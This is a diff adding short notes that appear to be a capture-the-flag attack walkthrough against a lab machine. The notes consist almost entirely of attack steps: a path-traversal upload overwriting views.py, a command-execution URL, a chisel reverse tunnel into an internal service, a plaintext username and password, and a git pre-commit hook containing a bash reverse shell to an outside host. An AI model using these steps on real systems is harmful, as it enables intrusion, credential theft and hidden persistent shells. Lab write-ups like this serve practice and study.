@@ -1,0 +1,27 @@
+http://10.10.11.164/console
+
+upload:
+--> filename="/app/app/views.py"
+
+command execution:
+http://10.10.11.164/run/<command>
+
+shell:
+http://10.10.11.164/kevgo/x
+
+
+$ ./chisel server --reverse --port 6969
+app# ./chisel client 10.10.14.91:6969 R:3000:10.10.11.164:3000
+
+127.0.0.1:3000
+user: dev01
+pass: Soulless_Developer#2022
+
+--> ssh-key
+
+dev01$ nano ~/.git/hooks/pre-commit
+
+#!/bin/bash
+bash -i >& /dev/tcp/10.10.14.157/4554 0>&1
+
+dev01$ chmod +x pre-commit
